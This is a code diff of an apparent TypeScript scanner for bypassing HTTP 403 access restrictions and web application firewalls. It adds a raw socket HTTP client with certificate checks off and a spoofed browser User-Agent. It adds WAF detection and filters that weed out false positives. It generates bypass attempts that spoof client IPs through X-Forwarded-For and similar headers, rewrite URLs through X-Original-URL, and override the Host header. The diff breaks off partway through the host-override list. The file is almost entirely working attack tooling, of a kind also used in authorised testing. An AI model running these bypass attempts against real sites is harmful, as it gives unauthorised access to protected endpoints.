@@ -1,10 +1,15 @@
-import * as http from 'http';
-import * as https from 'https';
+import * as net from 'net';
+import * as tls from 'tls';
 
 const corsHeaders = {
     'Access-Control-Allow-Origin': '*',
     'Access-Control-Allow-Headers': 'authorization, content-type',
 };
+
+const DEFAULT_UA = 'Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/125.0.0.0 Safari/537.36';
+const MAX_BODY_BYTES = 1_500_000;
+
+type Confidence = 'high' | 'medium' | 'low';
 
 interface BypassResult {
     technique: string;
@@ -13,32 +18,331 @@ interface BypassResult {
     statusCode: number;
     contentLength: number;
     success: boolean;
+    kind: 'bypass' | 'partial';
     evidence: string;
     headers?: Record<string, string>;
     responseTime: number;
     isWaf?: boolean;
-    confidence: 'high' | 'medium' | 'low';
+    confidence: Confidence;
+    title?: string;
+    method?: string;
+    httpVersion?: string;
+    alsoVia?: string[];
+    bodyHash?: string;
 }
 
 interface BaselineInfo {
-    bodyHash: string;
-    contentLength: number;
-    statusCode: number;
+    status: number;
+    length: number;
     title: string;
-    bodySnippet: string;
+    body: string;
+    textTokens: Set<string>;
 }
 
-const parseTitle = (html: string) => {
+interface RawResponse {
+    status: number;
+    headers: Record<string, string>;
+    body: string;
+    location: string;
+    time: number;
+}
+
+interface RawRequestOptions {
+    method?: string;
+    headers?: Record<string, string>;
+    body?: string;
+    pathOverride?: string;
+    timeoutMs?: number;
+    httpVersion?: '1.0' | '1.1';
+    omitHost?: boolean;
+    chunked?: boolean;
+    maxBodyBytes?: number;
+}
+
+// ──────────────────────────────────────────
+// RAW HTTP CLIENT
+// Native net/tls so we control the exact request line, HTTP version,
+// Host header presence, path encoding, and header order. This is what
+// makes un-normalized path and protocol tests meaningful.
+// ──────────────────────────────────────────
+function decodeChunked(buf: Buffer): Buffer | null {
+    const out: Buffer[] = [];
+    let pos = 0;
+
+    while (true) {
+        const lineEnd = buf.indexOf('\r\n', pos);
+        if (lineEnd === -1) return null;
+
+        const sizeLine = buf.subarray(pos, lineEnd).toString('latin1').split(';')[0].trim();
+        const size = parseInt(sizeLine, 16);
+        if (Number.isNaN(size)) return null;
+
+        pos = lineEnd + 2;
+        if (size === 0) return Buffer.concat(out);
+        if (buf.length < pos + size + 2) return null;
+
+        out.push(buf.subarray(pos, pos + size));
+        pos += size + 2;
+    }
+}
+
+function parseHttpResponse(buf: Buffer, startedAt: number): RawResponse | null {
+    const headerEnd = buf.indexOf('\r\n\r\n');
+    if (headerEnd === -1) return null;
+
+    const head = buf.subarray(0, headerEnd).toString('latin1');
+    const bodyBuf = buf.subarray(headerEnd + 4);
+    const lines = head.split('\r\n');
+    const statusMatch = lines[0]?.match(/^HTTP\/[\d.]+\s+(\d{3})/);
+    if (!statusMatch) return null;
+
+    const status = Number(statusMatch[1]);
+    const headers: Record<string, string> = {};
+
+    for (let i = 1; i < lines.length; i++) {
+        const line = lines[i];
+        const colon = line.indexOf(':');
+        if (colon <= 0) continue;
+        const key = line.slice(0, colon).trim().toLowerCase();
+        const value = line.slice(colon + 1).trim();
+        headers[key] = headers[key] ? `${headers[key]}, ${value}` : value;
+    }
+
+    let body = bodyBuf;
+    const transferEncoding = (headers['transfer-encoding'] || '').toLowerCase();
+
+    if (transferEncoding.includes('chunked')) {
+        const decoded = decodeChunked(bodyBuf);
+        if (decoded) body = decoded;
+    } else if (headers['content-length'] !== undefined) {
+        const length = parseInt(headers['content-length'], 10);
+        if (!Number.isNaN(length) && length >= 0 && bodyBuf.length > length) {
+            body = bodyBuf.subarray(0, length);
+        }
+    }
+
+    return {
+        status,
+        headers,
+        body: body.toString('utf8'),
+        location: headers['location'] || '',
+        time: Date.now() - startedAt,
+    };
+}
+
+function rawHTTPRequest(urlStr: string, options: RawRequestOptions = {}): Promise<RawResponse | null> {
+    return new Promise((resolve) => {
+        let parsed: URL;
+        try {
+            parsed = new URL(urlStr);
+        } catch {
+            return resolve(null);
+        }
+
+        const isHttps = parsed.protocol === 'https:';
+        const host = parsed.hostname.replace(/^\[|\]$/g, '');
+        const port = parsed.port ? Number(parsed.port) : isHttps ? 443 : 80;
+        const path = options.pathOverride !== undefined
+            ? options.pathOverride
+            : `${parsed.pathname}${parsed.search}`;
+
+        const headers: Record<string, string> = {
+            'User-Agent': DEFAULT_UA,
+            'Accept': 'text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,*/*;q=0.8',
+            'Accept-Language': 'en-US,en;q=0.9',
+            'Accept-Encoding': 'identity',
+            'Connection': 'close',
+            ...(options.headers || {}),
+        };
+
+        const hasHeader = (name: string) =>
+            Object.keys(headers).some(key => key.toLowerCase() === name.toLowerCase());
+
+        if (options.omitHost) {
+            for (const key of Object.keys(headers)) {
+                if (key.toLowerCase() === 'host') delete headers[key];
+            }
+        } else if (!hasHeader('host')) {
+            headers['Host'] = parsed.host;
+        }
+
+        if (options.body !== undefined && !options.chunked && !hasHeader('content-length')) {
+            headers['Content-Length'] = String(Buffer.byteLength(options.body));
+        }
+
+        const headerBlock = Object.entries(headers)
+            .map(([key, value]) => `${key}: ${value}`)
+            .join('\r\n');
+        const requestText =
+            `${options.method || 'GET'} ${path || '/'} HTTP/${options.httpVersion || '1.1'}\r\n` +
+            `${headerBlock}\r\n\r\n${options.body ?? ''}`;
+
+        const startedAt = Date.now();
+        const timeoutMs = options.timeoutMs ?? 5000;
+        const maxBodyBytes = options.maxBodyBytes ?? MAX_BODY_BYTES;
+        const chunks: Buffer[] = [];
+        let total = 0;
+        let settled = false;
+        let socket: net.Socket;
+
+        const done = (response: RawResponse | null) => {
+            if (settled) return;
+            settled = true;
+            try { socket.destroy(); } catch { /* already closed */ }
+            resolve(response);
+        };
+
+        try {
+            socket = isHttps
+                ? tls.connect({
+                    host,
+                    port,
+                    servername: net.isIP(host) ? undefined : host,
+                    rejectUnauthorized: false,
+                    ALPNProtocols: ['http/1.1'],
+                })
+                : net.connect({ host, port });
+        } catch {
+            return resolve(null);
+        }
+
+        // On timeout keep whatever has already arrived instead of discarding a
+        // complete response whose connection simply stayed open.
+        socket.setTimeout(timeoutMs, () => done(parseHttpResponse(Buffer.concat(chunks), startedAt)));
+        socket.on('error', () => done(null));
+
+        const writeRequest = () => {
+            try {
+                socket.write(Buffer.from(requestText, 'utf8'));
+            } catch {
+                done(null);
+            }
+        };
+
+        if (isHttps) socket.once('secureConnect', writeRequest);
+        else socket.once('connect', writeRequest);
+
+        socket.on('data', (chunk: Buffer) => {
+            if (settled) return;
+
+            chunks.push(chunk);
+            total += chunk.length;
+
+            if (total >= maxBodyBytes) {
+                done(parseHttpResponse(Buffer.concat(chunks).subarray(0, maxBodyBytes), startedAt));
+                return;
+            }
+
+            const buf = Buffer.concat(chunks);
+            const headerEnd = buf.indexOf('\r\n\r\n');
+            if (headerEnd === -1) return;
+
+            const parsedResponse = parseHttpResponse(buf, startedAt);
+            if (!parsedResponse) return;
+
+            const bodyLength = buf.length - (headerEnd + 4);
+            const transferEncoding = (parsedResponse.headers['transfer-encoding'] || '').toLowerCase();
+            const contentLength = parsedResponse.headers['content-length'];
+
+            if (transferEncoding.includes('chunked')) {
+                if (decodeChunked(buf.subarray(headerEnd + 4)) !== null) done(parsedResponse);
+            } else if (contentLength !== undefined) {
+                const expected = parseInt(contentLength, 10);
+                if (!Number.isNaN(expected) && bodyLength >= expected) done(parsedResponse);
+            } else if (parsedResponse.status === 204 || parsedResponse.status === 304) {
+                done(parsedResponse);
+            }
+        });
+
+        const finish = () => {
+            if (settled) return;
+            done(parseHttpResponse(Buffer.concat(chunks), startedAt));
+        };
+
+        socket.on('end', finish);
+        socket.on('close', finish);
+    });
+}
+
+// ──────────────────────────────────────────
+// BODY FINGERPRINTING & FALSE-POSITIVE ENGINE
+// ──────────────────────────────────────────
+function parseTitle(html: string): string {
     const match = html.match(/<title[^>]*>([^<]+)<\/title>/i);
     return match ? match[1].trim() : '';
-};
+}
 
-// WAF detection — comprehensive
+function visibleText(html: string): string {
+    return html
+        .replace(/<script\b[\s\S]*?<\/script>/gi, ' ')
+        .replace(/<style\b[\s\S]*?<\/style>/gi, ' ')
+        .replace(/<!--[\s\S]*?-->/g, ' ')
+        .replace(/<[^>]+>/g, ' ')
+        .replace(/&nbsp;/gi, ' ')
+        .replace(/&[a-z]+;/gi, ' ')
+        .replace(/\s+/g, ' ')
+        .trim();
+}
+
+function textTokens(text: string): Set<string> {
+    const tokens = new Set<string>();
+    const words = text.toLowerCase().match(/[a-z0-9_@.-]{3,}/g) || [];
+    for (const word of words) tokens.add(word);
+    return tokens;
+}
+
+function jaccard(a: Set<string>, b: Set<string>): number {
+    if (a.size === 0 || b.size === 0) return 0;
+    let intersection = 0;
+    for (const item of a) if (b.has(item)) intersection++;
+    return intersection / (a.size + b.size - intersection);
+}
+
+function bodySimilarity(body: string, reference: BaselineInfo): number {
+    if (!body || !reference.body) return 0;
+
+    const candidateTokens = textTokens(visibleText(body));
+    const tokenScore = jaccard(candidateTokens, reference.textTokens);
+
+    const lengthRatio = Math.min(body.length, reference.length) / Math.max(body.length, reference.length, 1);
+
+    const titleA = parseTitle(body).toLowerCase();
+    const titleB = reference.title.toLowerCase();
+    const titleScore = titleA && titleB && titleA === titleB ? 1 : 0;
+
+    return Math.round((tokenScore * 60) + (lengthRatio * 30) + (titleScore * 10));
+}
+
+function quickHash(text: string): string {
+    const cleaned = text
+        .replace(/[0-9a-f]{16,}/gi, '')
+        .replace(/[A-Za-z0-9+/=]{24,}/g, '')
+        .replace(/\b\d{8,}\b/g, '')
+        .replace(/\s+/g, ' ')
+        .slice(0, 8000);
+
+    let hash = 5381;
+    for (let i = 0; i < cleaned.length; i++) {
+        hash = ((hash << 5) + hash) ^ cleaned.charCodeAt(i);
+    }
+    return (hash >>> 0).toString(36);
+}
+
+function makeBaseline(response: RawResponse): BaselineInfo {
+    return {
+        status: response.status,
+        length: response.body.length,
+        title: parseTitle(response.body),
+        body: response.body,
+        textTokens: textTokens(visibleText(response.body)),
+    };
+}
+
 const WAF_FINGERPRINTS = [
-    { name: 'Cloudflare', body: ['cloudflare', 'cf-ray', 'checking your browser'], header: ['cf-ray'] },
+    { name: 'Cloudflare', body: ['cloudflare', 'cf-ray', 'checking your browser', 'attention required'], header: ['cf-ray', 'cf-mitigated'] },
     { name: 'Akamai', body: ['akamai', 'access denied', 'reference #'], header: ['x-akamai-request-id'] },
     { name: 'Imperva', body: ['incapsula', 'imperva', 'incident id'], header: ['x-iinfo'] },
-    { name: 'AWS WAF', body: ['awswaf', 'request blocked'], header: ['x-amzn-requestid'] },
+    { name: 'AWS WAF', body: ['awswaf', 'request blocked'], header: ['x-amzn-requestid', 'x-amzn-waf-action'] },
     { name: 'F5 BIG-IP', body: ['the requested url was rejected', 'request rejected'], header: ['x-wa-info'] },
     { name: 'ModSecurity', body: ['mod_security', 'not acceptable', 'security violation'], header: [] },
     { name: 'Wordfence', body: ['wordfence', 'a potentially unsafe operation'], header: [] },
@@ -47,134 +351,95 @@ const WAF_FINGERPRINTS = [
     { name: 'Barracuda', body: ['barracuda', 'web application firewall'], header: [] },
 ];
 
-function detectWaf(body: string, headers: Record<string, any>, status: number): { isWaf: boolean; name: string } {
+const WAF_STRONG_BODY = /(attention required|checking your browser|access denied|request blocked|request rejected|not acceptable|security violation|potentially unsafe operation|incident id|ddos-guard|please wait while|web application firewall)/i;
+
+function detectWaf(body: string, headers: Record<string, string>, status: number): { isWaf: boolean; name: string } {
     const lowerBody = body.toLowerCase();
+    const blockingStatus = [401, 403, 406, 429, 502, 503, 520, 521, 522, 523, 524].includes(status);
+    const strongBody = WAF_STRONG_BODY.test(body);
+
     for (const waf of WAF_FINGERPRINTS) {
-        const bodyMatch = waf.body.some(p => lowerBody.includes(p));
-        const headerMatch = waf.header.some(h => headers[h] !== undefined);
-        if (bodyMatch || headerMatch) return { isWaf: true, name: waf.name };
+        const bodyMatch = waf.body.some(pattern => lowerBody.includes(pattern));
+        // Never treat a normal 200 response as a WAF block just because the CDN
+        // adds a header such as `cf-ray` or the page mentions "Cloudflare".
+        const headerMatch = blockingStatus && waf.header.some(header => headers[header] !== undefined);
+        if (headerMatch) return { isWaf: true, name: waf.name };
+        if (bodyMatch && (blockingStatus || strongBody)) return { isWaf: true, name: waf.name };
     }
-    // Generic WAF detection
-    if ((status === 403 || status === 429 || status === 406) &&
-        (lowerBody.includes('blocked') || lowerBody.includes('denied') || lowerBody.includes('security'))) {
+
+    if (blockingStatus &&
+        (lowerBody.includes('blocked') ||
+            lowerBody.includes('denied') ||
+            lowerBody.includes('security') ||
+            lowerBody.includes('captcha'))) {
         return { isWaf: true, name: 'Generic WAF' };
     }
+
     return { isWaf: false, name: '' };
 }
 
-// More accurate hashing — strips dynamic content
-function quickHash(s: string): string {
-    let hash = 0;
-    const str = s.replace(/[0-9a-zA-Z]{32,}/g, '').replace(/[0-9]+/g, '').replace(/\s+/g, ' ');
-    for (let i = 0; i < Math.min(str.length, 5000); i++) {
-        const chr = str.charCodeAt(i);
-        hash = ((hash << 5) - hash) + chr;
-        hash |= 0;
+const STRONG_ERROR_PATTERNS = [
+    'page not found',
+    '404 not found',
+    'does not exist',
+    'error 404',
+    'bad request',
+    'service unavailable',
+    'under maintenance',
+    'coming soon',
+    'request blocked',
+    'access denied',
+    'you are not authorized',
+    'permission denied',
+    '403 forbidden',
+];
+
+const DEFAULT_PAGE_PATTERNS = [
+    'it works!',
+    'welcome to nginx',
+    'apache2 default page',
+    'test page for the apache',
+    'iis windows server',
+    'this is the default index page',
+];
+
+function looksLikeErrorPage(body: string, text: string): boolean {
+    if (/type=["']password["']/i.test(body) && /(login|sign in|signin|username|password)/i.test(text)) {
+        return true;
     }
-    return hash.toString(36);
+
+    if (STRONG_ERROR_PATTERNS.some(pattern => text.includes(pattern))) {
+        return body.length < 6000;
+    }
+
+    if (text.includes('not found') && body.length < 2500) return true;
+
+    if ((text.includes('access denied') || text.includes('forbidden') || text.includes('unauthorized')) && body.length < 5000) {
+        return true;
+    }
+
+    return false;
 }
 
-// Structural similarity check (0-100)
-function bodySimilarity(a: string, b: string): number {
-    if (!a || !b) return 0;
-    const hashA = quickHash(a);
-    const hashB = quickHash(b);
-    if (hashA === hashB) return 100;
-
-    const lenDiff = Math.abs(a.length - b.length);
-    const maxLen = Math.max(a.length, b.length, 1);
-    const lenSimilarity = 100 - (lenDiff / maxLen * 100);
-
-    const titleA = parseTitle(a);
-    const titleB = parseTitle(b);
-    const titleMatch = titleA && titleB && titleA === titleB ? 30 : 0;
-
-    return Math.min(100, Math.round(lenSimilarity * 0.7 + titleMatch));
+function looksLikeDefaultPage(text: string): boolean {
+    return DEFAULT_PAGE_PATTERNS.some(pattern => text.includes(pattern));
 }
 
-// ──────────────────────────────────────────
-// RAW HTTP CLIENT (Un-normalized paths)
-// ──────────────────────────────────────────
-async function rawHTTPRequest(
-    urlStr: string,
-    method: string = 'GET',
-    headers: Record<string, string> = {},
-    overridePath?: string
-): Promise<{ status: number; length: number; time: number; location: string; body: string; headers: Record<string, string> } | null> {
-    return new Promise((resolve) => {
-        const start = Date.now();
-        let isDone = false;
-        const timeout = 8000;
+function confidenceFor200(response: RawResponse, baseline: BaselineInfo, simTarget: number): Confidence {
+    const title = parseTitle(response.body);
+    const improvedFromDenied = baseline.status === 401 || baseline.status === 403;
+    const clearlyDifferent = simTarget < 55;
 
-        const done = (result: any) => {
-            if (isDone) return;
-            isDone = true;
-            resolve(result);
-        };
-
-        try {
-            const parsed = new URL(urlStr);
-            const isHttps = parsed.protocol === 'https:';
-            const lib = isHttps ? https : http;
-
-            const path = overridePath || (parsed.pathname + parsed.search);
-            const port = parsed.port || (isHttps ? 443 : 80);
-
-            const options: any = {
-                hostname: parsed.hostname,
-                port,
-                path,
-                method,
-                headers: {
-                    'User-Agent': 'Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/125.0.0.0 Safari/537.36',
-                    'Accept': 'text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,*/*;q=0.8',
-                    'Accept-Language': 'en-US,en;q=0.9',
-                    'Accept-Encoding': 'identity',
-                    'Connection': 'close',
-                    ...headers,
-                },
-                rejectUnauthorized: false,
-                timeout,
-            };
-
-            const req = lib.request(options, (res: http.IncomingMessage) => {
-                let data = '';
-                res.on('data', (chunk) => {
-                    data += chunk.toString('utf8');
-                    if (data.length > 2 * 1024 * 1024) res.destroy();
-                });
-                res.on('end', () => {
-                    done({
-                        status: res.statusCode || 500,
-                        length: data.length,
-                        time: Date.now() - start,
-                        location: (res.headers.location || '') as string,
-                        body: data,
-                        headers: res.headers as Record<string, string>,
-                    });
-                });
-                res.on('error', () => done(null));
-            });
-
-            const timer = setTimeout(() => {
-                req.destroy();
-                done(null);
-            }, timeout);
-
-            req.on('error', () => {
-                clearTimeout(timer);
-                done(null);
-            });
-            req.on('close', () => clearTimeout(timer));
-            req.end();
-        } catch (e) {
-            done(null);
-        }
-    });
+    if (response.body.length > 1200 && title.length > 3 && title !== baseline.title && clearlyDifferent) return 'high';
+    if (response.body.length > 400 && (title !== baseline.title || simTarget < 70)) return 'medium';
+    // A denied endpoint answering 200 with different content is meaningful even
+    // when the body is short (e.g. "Bypassed", JSON status, or a tiny stub).
+    if (improvedFromDenied && clearlyDifferent && response.body.length >= 12) return 'medium';
+    return 'low';
 }
 
 // ──────────────────────────────────────────
-// PARALLEL BATCH RUNNER WITH STRICT VALIDATION
+// TEST CASE MODEL
 // ──────────────────────────────────────────
 interface TestCase {
     technique: string;
@@ -183,202 +448,1095 @@ interface TestCase {
     pathOverride?: string;
     method: string;
     headers: Record<string, string>;
+    httpVersion?: '1.0' | '1.1';
+    omitHost?: boolean;
+    chunked?: boolean;
+    body?: string;
+    priority: 1 | 2 | 3;
 }
 
-async function runBatch(
-    tests: TestCase[],
-    origStatus: number,
-    baseline: BaselineInfo,
-    homepageBaseline: BaselineInfo | null,
-    concurrency: number = 12
-): Promise<BypassResult[]> {
-    const results: BypassResult[] = [];
+interface AddOptions {
+    url?: string;
+    pathOverride?: string;
+    method?: string;
+    headers?: Record<string, string>;
+    httpVersion?: '1.0' | '1.1';
+    omitHost?: boolean;
+    chunked?: boolean;
+    body?: string;
+    priority?: 1 | 2 | 3;
+}
 
-    for (let i = 0; i < tests.length; i += concurrency) {
-        const batch = tests.slice(i, i + concurrency);
-        const batchResults = await Promise.allSettled(
-            batch.map(async (test): Promise<BypassResult | null> => {
-                const resp = await rawHTTPRequest(test.url, test.method, test.headers, test.pathOverride);
-                if (!resp) return null;
-                if (resp.status >= 500) return null;
-                if (resp.status === origStatus && Math.abs(resp.length - baseline.contentLength) < 15) return null;
+function buildTestCases(origin: string, pathname: string, search: string, cleanPath: string): TestCase[] {
+    const tests: TestCase[] = [];
+    const seen = new Set<string>();
 
-                const title = parseTitle(resp.body);
-                const wafCheck = detectWaf(resp.body, resp.headers, resp.status);
+    // Strip a trailing slash for variant generation, but keep the real target
+    // URL intact so the baseline path is not silently changed.
+    const p = pathname.replace(/\/+$/, '');
+    const baseTarget = `${origin}${pathname}${search}`;
+    const query = search || '';
+    const targetHost = new URL(origin).host;
 
-                // ── STRICT FALSE POSITIVE ELIMINATION ──
+    const withPath = (value: string): string => {
+        let output = value.startsWith('/') ? value : `/${value}`;
+        if (query && !output.includes('?')) {
+            const hashIndex = output.indexOf('#');
+            output = hashIndex === -1
+                ? `${output}${query}`
+                : `${output.slice(0, hashIndex)}${query}${output.slice(hashIndex)}`;
+        }
+        return output;
+    };
 
-                let isSuccess = false;
-                let confidence: 'high' | 'medium' | 'low' = 'low';
-                let evidence = '';
+    const add = (category: string, technique: string, options: AddOptions = {}) => {
+        const method = (options.method || 'GET').toUpperCase();
+        const headers = options.headers || {};
+        const url = options.url || baseTarget;
+        const signature = [
+            method,
+            url,
+            options.pathOverride || '',
+            JSON.stringify(Object.keys(headers).sort().map(key => [key, headers[key]])),
+            options.httpVersion || '1.1',
+            options.omitHost ? 'no-host' : 'host',
+            options.chunked ? 'chunked' : '',
+        ].join('|');
 
-                if (resp.status >= 200 && resp.status < 300) {
-                    // Rule 1: WAF block page masquerading as 200 → REJECT
-                    if (wafCheck.isWaf) {
-                        return null;
-                    }
+        if (seen.has(signature)) return;
+        seen.add(signature);
 
-                    // Rule 2: Same body as the 403 page → REJECT (server just returns 200 with 403 content)
-                    const simToBaseline = bodySimilarity(resp.body, baseline.bodySnippet);
-                    if (simToBaseline > 85) {
-                        return null;
-                    }
+        tests.push({
+            technique,
+            category,
+            url,
+            method,
+            headers,
+            pathOverride: options.pathOverride,
+            httpVersion: options.httpVersion,
+            omitHost: options.omitHost,
+            chunked: options.chunked,
+            body: options.body,
+            priority: options.priority || 1,
+        });
+    };
 
-                    // Rule 3: Same body as homepage → REJECT (redirect to homepage is NOT a bypass)
-                    if (homepageBaseline) {
-                        const simToHomepage = bodySimilarity(resp.body, homepageBaseline.bodySnippet);
-                        if (simToHomepage > 80) {
-                            return null;
-                        }
-                    }
+    // ═══════════════════════════════════════════
+    // 1. IP / PROXY HEADER SPOOFING
+    // ═══════════════════════════════════════════
+    const coreIpHeaders = [
+        'X-Forwarded-For',
+        'X-Real-IP',
+        'X-Client-IP',
+        'X-Remote-IP',
+        'X-Originating-IP',
+        'True-Client-IP',
+        'Cluster-Client-IP',
+        'CF-Connecting-IP',
+        'X-ProxyUser-Ip',
+        'Forwarded',
+    ];
+    const coreIps = ['127.0.0.1', '127.0.0.2', 'localhost', '0.0.0.0', '::1', '2130706433', '0x7f000001', '10.0.0.1'];
 
-                    // Rule 4: Empty or tiny responses → REJECT
-                    if (resp.length < 50) {
-                        return null;
-                    }
-
-                    // Rule 5: Generic error/fallback pages → REJECT
-                    const lowerBody = resp.body.toLowerCase();
-                    if (lowerBody.includes('page not found') || lowerBody.includes('not found') ||
-                        lowerBody.includes('does not exist') || lowerBody.includes('error 404') ||
-                        lowerBody.includes('bad request') || lowerBody.includes('service unavailable') ||
-                        lowerBody.includes('under maintenance') || lowerBody.includes('coming soon')) {
-                        return null;
-                    }
-
-                    // Rule 6: Body still contains access-denied language → NOT a real bypass
-                    if (lowerBody.includes('access denied') || lowerBody.includes('forbidden') ||
-                        lowerBody.includes('you are not authorized') || lowerBody.includes('permission denied') ||
-                        lowerBody.includes('403 forbidden') || lowerBody.includes('unauthorized')) {
-                        // Only reject if the body is short (likely an error page)
-                        if (resp.length < 5000) return null;
-                    }
-
-                    // Rule 7: Default/blank server pages → REJECT
-                    if (lowerBody.includes('it works!') || lowerBody.includes('welcome to nginx') ||
-                        lowerBody.includes('apache2 default page') || lowerBody.includes('iis windows server')) {
-                        return null;
-                    }
-
-                    // Passed all filters → GENUINE BYPASS
-                    isSuccess = true;
-                    evidence = `Distinct HTTP 200 response (${resp.length}B) | Title: "${title || 'N/A'}"`;
-
-                    // Determine confidence with stricter criteria
-                    if (resp.length > 1000 && title && title !== baseline.title && title.length > 3) {
-                        confidence = 'high';
-                        evidence += ' | Unique title + substantial content';
-                    } else if (resp.length > 500 && title && title !== baseline.title) {
-                        confidence = 'medium';
-                    } else if (resp.length > 200) {
-                        confidence = 'low';
-                    } else {
-                        confidence = 'low';
-                    }
-                }
-
-                // Redirect responses
-                if (resp.status >= 300 && resp.status < 400) {
-                    const loc = resp.location.toLowerCase();
-
-                    // STRICT redirect filtering — these are NOT bypasses:
-                    if (!loc) return null;
-                    if (loc === '/') return null;                              // Homepage redirect
-                    if (loc === '/' + '') return null;
-                    if (loc.includes('login')) return null;                    // Auth redirect
-                    if (loc.includes('signin')) return null;
-                    if (loc.includes('auth')) return null;
-                    if (loc.includes('error')) return null;
-                    if (loc.includes('denied')) return null;
-                    if (loc.includes('forbidden')) return null;
-                    if (loc.includes('404')) return null;
-                    if (loc.includes('not-found')) return null;
-
-                    // Check if redirect goes to same domain root
-                    try {
-                        const locUrl = new URL(loc, test.url);
-                        if (locUrl.pathname === '/' || locUrl.pathname === '') return null;
-
-                        // Check if redirect destination matches homepage
-                        if (homepageBaseline) {
-                            const destResp = await rawHTTPRequest(locUrl.toString(), 'GET', {});
-                            if (destResp) {
-                                const simToHome = bodySimilarity(destResp.body, homepageBaseline.bodySnippet);
-                                if (simToHome > 80) return null; // Redirects to homepage content
-                            }
-                        }
-                    } catch { /* ignore URL parse errors */ }
-
-                    isSuccess = true;
-                    confidence = 'medium';
-                    evidence = `Redirect ${resp.status} → ${resp.location}`;
-                }
-
-                // Status changed from 403 to something else interesting (401 = protected, 405 = exists)
-                if (!isSuccess && resp.status !== origStatus) {
-                    if (resp.status === 401) {
-                        isSuccess = true;
-                        confidence = 'medium';
-                        evidence = `Status changed: ${origStatus} → 401 (Authentication Required — endpoint exists)`;
-                    } else if (resp.status === 405) {
-                        isSuccess = true;
-                        confidence = 'low';
-                        evidence = `Status changed: ${origStatus} → 405 (Method Not Allowed — endpoint exists)`;
-                    }
-                }
-
-                if (!isSuccess) return null;
-
-                return {
-                    technique: test.technique,
-                    category: test.category,
-                    url: test.pathOverride ? `${new URL(test.url).origin}${test.pathOverride}` : test.url,
-                    statusCode: resp.status,
-                    contentLength: resp.length,
-                    success: isSuccess,
-                    evidence,
-                    headers: Object.keys(test.headers).length > 2 ? test.headers : undefined,
-                    responseTime: resp.time,
-                    isWaf: wafCheck.isWaf,
-                    confidence,
-                };
-            })
-        );
-
-        for (const r of batchResults) {
-            if (r.status === 'fulfilled' && r.value) {
-                // Deduplicate: skip if we already have a result with same status + similar content length
-                const isDupe = results.some(existing =>
-                    existing.statusCode === r.value!.statusCode &&
-                    Math.abs(existing.contentLength - r.value!.contentLength) < 50 &&
-                    existing.category === r.value!.category
-                );
-                if (!isDupe) {
-                    results.push(r.value);
-                }
-            }
+    for (const header of coreIpHeaders) {
+        for (const ip of coreIps) {
+            const value = header === 'Forwarded'
+                ? `for=${ip};proto=https;host=localhost`
+                : ip;
+            add('IP Spoofing', `${header}: ${ip}`, {
+                url: baseTarget,
+                headers: { [header]: value },
+                priority: ip === '127.0.0.1' ? 1 : 2,
+            });
         }
     }
 
-    return results;
+    const extendedIpHeaders = [
+        'X-Forward-For',
+        'X-Forwarded-For-Original',
+        'X-Forwarded-By',
+        'X-Forwarded-For-Ip',
+        'X-Originally-Forwarded-For',
+        'X-True-IP',
+        'X-Real-Ip',
+        'X-Custom-IP-Authorization',
+        'X-Forwarded-Server',
+        'Fastly-Client-IP',
+        'X-Azure-ClientIP',
+        'X-Azure-SocketIP',
+        'X-Sucuri-ClientIP',
+        'X-Envoy-External-Address',
+        'Forwarded-For',
+        'Forwarded-For-Ip',
+        'Client-IP',
+        'X-ProxyUser-IP',
+        'X-Remote-Addr',
+        'X-Original-Remote-Addr',
+    ];
+    for (const header of extendedIpHeaders) {
+        add('IP Spoofing', `${header}: 127.0.0.1`, {
+            url: baseTarget,
+            headers: { [header]: '127.0.0.1' },
+            priority: 2,
+        });
+    }
+
+    const extendedIps = [
+        '127.0.0.1:80',
+        '127.0.0.1:443',
+        '127.0.0.1:0',
+        'http://127.0.0.1',
+        'https://127.0.0.1',
+        '[::1]',
+        '[::1]:80',
+        '[::1]:443',
+        '0177.0.0.1',
+        '0177.1',
+        '0',
+        '*',
+        'null',
+        'norealhost',
+        '192.168.0.1',
+        '172.16.0.1',
+        '8.8.8.8',
+        '127.0.0.1, 127.0.0.1',
+        '127.0.0.1, 8.8.8.8',
+    ];
+    for (const ip of extendedIps) {
+        add('IP Spoofing', `X-Forwarded-For: ${ip}`, {
+            url: baseTarget,
+            headers: { 'X-Forwarded-For': ip },
+            priority: 2,
+        });
+    }
+
+    // ═══════════════════════════════════════════
+    // 2. URL OVERRIDE / REWRITE HEADERS
+    // ═══════════════════════════════════════════
+    const urlHeaders = [
+        'X-Original-URL',
+        'X-Original-URI',
+        'X-Original-Path',
+        'X-Rewrite-URL',
+        'X-Forwarded-Prefix',
+        'X-Forwarded-Path',
+        'X-Forwarded-Uri',
+        'X-Envoy-Original-Path',
+        'X-HTTP-DestinationURL',
+        'X-Request-Uri',
+        'Request-Uri',
+        'Uri',
+        'Url',
+        'Destination',
+        'X-Forwarded',
+    ];
+    for (const header of urlHeaders) {
+        add('URL Override', `${header}: ${cleanPath}`, {
+            url: `${origin}/`,
+            headers: { [header]: cleanPath },
+            priority: 1,
+        });
+        add('URL Override', `${header}: ${cleanPath} (on target)`, {
+            url: baseTarget,
+            headers: { [header]: cleanPath },
+            priority: 2,
+        });
+    }
+
+    for (const value of [
+        cleanPath,
+        `//${cleanPath.replace(/^\//, '')}`,
+        `/%2f${cleanPath.replace(/^\//, '')}`,
+        `/%252f${cleanPath.replace(/^\//, '')}`,
+        cleanPath.toUpperCase(),
+    ]) {
+        add('URL Override', `X-Original-URL: ${value}`, {
+            url: `${origin}/`,
+            headers: { 'X-Original-URL': value },
+            priority: 2,
+        });
+    }
+
+    add('URL Override', 'X-Original-URL + X-Forwarded-For', {
+        url: `${origin}/`,
+        headers: { 'X-Original-URL': cleanPath, 'X-Forwarded-For': '127.0.0.1' },
+        priority: 1,
+    });
+    add('URL Override', 'X-Rewrite-URL + X-Forwarded-For', {
+        url: `${origin}/`,
+        headers: { 'X-Rewrite-URL': cleanPath, 'X-Forwarded-For': '127.0.0.1' },
+        priority: 1,
+    });
+
+    // ═══════════════════════════════════════════
+    // 3. HOST OVERRIDE
+    // ═══════════════════════════════════════════
+    const hostValues = [
+        'localhost',
+        '127.0.0.1',
+        '127.0.0.1:80',
+        '127.0.0.1:443',
+        'localhost:80',
+        'localhost:443',
+        '[::1]',
+        '[::1]:80',
+        '0.0.0.0',
+        '0',
+        '*',
+        'internal',
+        'admin',
+        targetHost,
+    ];
